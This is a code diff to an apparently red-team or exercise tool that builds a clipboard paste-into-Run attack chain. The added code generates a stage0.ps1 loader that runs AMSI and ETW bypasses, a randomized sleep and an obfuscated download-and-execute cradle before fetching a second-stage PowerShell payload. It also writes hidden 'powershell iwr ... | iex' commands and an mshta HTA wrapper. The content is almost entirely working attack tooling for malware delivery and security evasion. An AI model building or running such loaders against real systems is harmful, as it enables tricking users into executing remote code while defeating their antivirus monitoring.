@@ -72,8 +72,8 @@ def _strip_ps1_comments(text):
 
 
 def _ps1_files():
-    """Return all .ps1 files under ROOT."""
-    return list(ROOT.glob('**/*.ps1'))
+    """Return all .ps1 files under ROOT, excluding the generated stage0 loader."""
+    return [p for p in ROOT.glob('**/*.ps1') if p.name != 'stage0.ps1']
 
 
 def _apply_hard_mode():
@@ -436,7 +436,14 @@ def _current_launch_diagnostics():
 
 
 def _apply_cradle_evasion():
-    """Rewrite the clipboard cradle in the participant page for the current evasion flags."""
+    """Rewrite the clipboard cradle in the participant page for the current evasion flags.
+
+    Evasion techniques are served in a separate stage0.ps1 loader instead of
+    being inlined in the clipboard command.  This keeps the pasted command
+    within the Windows Run dialog character limit while preserving all evasion
+    options.  The loader runs AMSI/ETW bypasses *before* downloading stage1.ps1
+    so AMSI never scans the main payload.
+    """
     index = ROOT / 'index.html'
     if not index.exists():
         return
@@ -447,20 +454,35 @@ def _apply_cradle_evasion():
     url = _current_stage1_url(m.group())
     if not url:
         return
+
+    needs_stage0 = (
+        _evasion_flags['amsi']
+        or _evasion_flags['etw']
+        or _evasion_flags['cradle']
+    )
+
+    if needs_stage0:
+        (ROOT / 'stage0.ps1').write_text(_generate_stage0(url))
+    else:
+        _remove_stage0()
+
     if _weapon_flags['lolbin']:
-        # LOLBin cradle: mshta fetches stage1.hta, whose VBScript runs the
-        # PowerShell cradle. Initial execution moves off powershell.exe.
-        _write_stage1_hta(url)
+        _write_stage1_hta(url, needs_stage0)
         hta_url = url.replace('stage1.ps1', 'stage1.hta')
         new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
     else:
         _remove_stage1_hta()
-        cmd = _build_cradle_command(url)
-        # The participant flow supports the Windows Run dialog only. Run
-        # launches the executable directly; it does not provide cmd.exe or
-        # parent-PowerShell parsing semantics. Keep the command measurable
-        # and report an explicit warning when it exceeds the Run budget.
-        new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
+        if needs_stage0:
+            stage0_url = url.replace('stage1.ps1', 'stage0.ps1')
+            new_line = (
+                'let PAYLOAD_COMMAND = '
+                f'`powershell -w hidden -c "iwr {stage0_url} -useb | iex"`;'
+            )
+        else:
+            new_line = (
+                'let PAYLOAD_COMMAND = '
+                f'`powershell -w hidden -c "iwr {url} -useb | iex"`;'
+            )
     html = html[:m.start()] + new_line + html[m.end():]
     index.write_text(html)
     launch = _launch_diagnostics(new_line.split('`', 2)[1])
@@ -491,6 +513,46 @@ def _obfuscate_cradle_execute(download_expr):
     inside the method call parentheses.
     """
     return f"$s=[scriptblock];$s::Create($({download_expr})).Invoke()"
+
+
+def _generate_stage0(stage1_url):
+    """Generate a small loader script that sets up evasion then downloads stage1.
+
+    By running the AMSI/ETW bypasses in a separate loader that is downloaded
+    and IEX'd first, the bypasses execute *before* AMSI scans stage1.ps1.
+    This keeps the clipboard cradle short enough for the Windows Run dialog
+    while preserving all evasion techniques.
+    """
+    f = _evasion_flags
+    parts = []
+    parts.append(
+        '[Net.ServicePointManager]::SecurityProtocol='
+        '[Net.SecurityProtocolType]::Tls12'
+    )
+    if f['amsi']:
+        parts.append(_AMSI_BYPASS.rstrip('\n'))
+    if f['etw']:
+        parts.append(
+            'Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)'
+        )
+        parts.append(_ETW_PATCH.rstrip('\n'))
+    if f['cradle']:
+        download = _obfuscate_cradle_download(stage1_url)
+        execute = _obfuscate_cradle_execute(download)
+        parts.append(execute)
+    else:
+        parts.append(
+            f"IEX((New-Object Net.WebClient).DownloadString('{stage1_url}'))"
+        )
+    return '\n'.join(parts) + '\n'
+
+
+def _remove_stage0():
+    """Remove stage0.ps1 and any stale .orig backup."""
+    for suffix in ('.ps1', '.ps1.orig'):
+        p = ROOT / ('stage0' + suffix)
+        if p.exists():
+            p.unlink()
 
 
 # ── Weaponization helpers ────────────────────────────────────────────────
@@ -575,15 +637,19 @@ def _weapon_body_transforms(text):
     return text
 
 
+_STAGE0_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage0\.ps1)""")
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
 _ENC_PAYLOAD_RE = re.compile(r'-enc\s+([A-Za-z0-9+/=]+)')
 
 
 def _current_stage1_url(cradle_text):
-    """Extract the stage1 URL from a cradle line (ps1, hta, or -enc form)."""
+    """Extract the stage1 URL from a cradle line (ps1, stage0, hta, or -enc form)."""
     m = _STAGE1_URL_RE.search(cradle_text)
     if m:
         return m.group(1)
+    m = _STAGE0_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1).replace('stage0.ps1', 'stage1.ps1')
     m = _STAGE1_HTA_URL_RE.search(cradle_text)
     if m:
         return m.group(1).replace('stage1.hta', 'stage1.ps1')
@@ -599,33 +665,13 @@ def _current_stage1_url(cradle_text):
     return None
 
 
-def _build_cradle_command(url):
-    """Build the PowerShell command for the given stage1 URL (evasion applied)."""
-    f = _evasion_flags
-    if not any(f.values()):
-        return f'iwr {url} -useb | iex'
-    parts = []
-    if f['amsi']:
-        parts.append(_AMSI_BYPASS.rstrip('\n'))
-    if f['etw']:
-        parts.append(_ETW_PATCH.rstrip('\n'))
-    # TLS 1.2 must be set in the cradle itself — the script-body header
-    # sets it too, but only after the cradle has already downloaded.
-    parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
-    prefix = ';'.join(parts)
-    if f['cradle']:
-        download = _obfuscate_cradle_download(url)
-        execute = _obfuscate_cradle_execute(download)
-    else:
-        execute = f"IEX((New-Object Net.WebClient).DownloadString('{url}'))"
-    if prefix:
-        return f'{prefix};{execute}'
-    return execute
-
-
-def _write_stage1_hta(url):
+def _write_stage1_hta(url, needs_stage0):
     """Serve stage1.hta: a VBScript wrapper that runs the PowerShell cradle via mshta."""
-    cmd = _build_cradle_command(url).replace('"', '""')
+    if needs_stage0:
+        download_url = url.replace('stage1.ps1', 'stage0.ps1')
+    else:
+        download_url = url
+    cmd = f'iwr {download_url} -useb | iex'
     hta = (
         '<html>\n<head>\n'
         '<HTA:APPLICATION ID="ttx" SHOWINTASKBAR="no" WINDOWSTATE="minimize" />\n'
